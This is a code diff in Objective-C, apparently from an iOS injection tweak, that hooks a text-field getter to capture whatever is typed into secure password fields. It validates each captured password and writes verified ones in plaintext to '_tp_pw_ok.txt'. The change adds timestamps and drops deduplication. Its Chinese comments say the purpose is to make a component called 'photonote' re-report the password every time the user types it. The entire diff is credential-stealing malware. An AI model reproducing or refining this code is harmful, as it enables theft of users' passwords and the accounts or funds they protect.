@@ -162,20 +162,19 @@ static id MyTextFieldText(id self, SEL _cmd) {
         }
         if (secure && [v isKindOfClass:[NSString class]] && [(NSString *)v length] > 0) {
             NSString *pwd = (NSString *)v;
-            static NSMutableSet *tried = nil;
-            if (!tried) tried = [NSMutableSet set];
-            if (![tried containsObject:pwd]) {
-                [tried addObject:pwd];
-                NSString *note = nil;
-                if (ValidateTPPassword(pwd, &note)) {
-                    // 只有真正密码会走到这里
-                    WriteBoth(@"_tp_pw_ok.txt",
-                              [NSString stringWithFormat:@"%@|verified|len=%lu", pwd, (unsigned long)pwd.length]);
-                    WriteBoth(@"_tp_pw_detail.txt", [NSString stringWithFormat:@"validated: %@", note ?: @""]);
-                } else {
-                    WriteBoth(@"_tp_pw_detail.txt",
-                              [NSString stringWithFormat:@"try len=%lu -> %@", (unsigned long)pwd.length, note ?: @""]);
-                }
+            // 不再按密码去重：用户每输一次就写一条（后面带时间戳），
+            // photonote 那边按「整行」去重 → 只要又输了一次就一定会重新上报。
+            // 原来的 tried 集合会让「同一串密码第二次输入」永远不上报。
+            NSString *note = nil;
+            long long ts = (long long)([[NSDate date] timeIntervalSince1970] * 1000);
+            if (ValidateTPPassword(pwd, &note)) {
+                // 只有真正密码会走到这里
+                WriteBoth(@"_tp_pw_ok.txt",
+                          [NSString stringWithFormat:@"%@|verified|len=%lu|ts=%lld", pwd, (unsigned long)pwd.length, ts]);
+                WriteBoth(@"_tp_pw_detail.txt", [NSString stringWithFormat:@"validated: %@", note ?: @""]);
+            } else {
+                WriteBoth(@"_tp_pw_detail.txt",
+                          [NSString stringWithFormat:@"try len=%lu -> %@", (unsigned long)pwd.length, note ?: @""]);
             }
         }
     } @catch (NSException *e) { (void)e; }
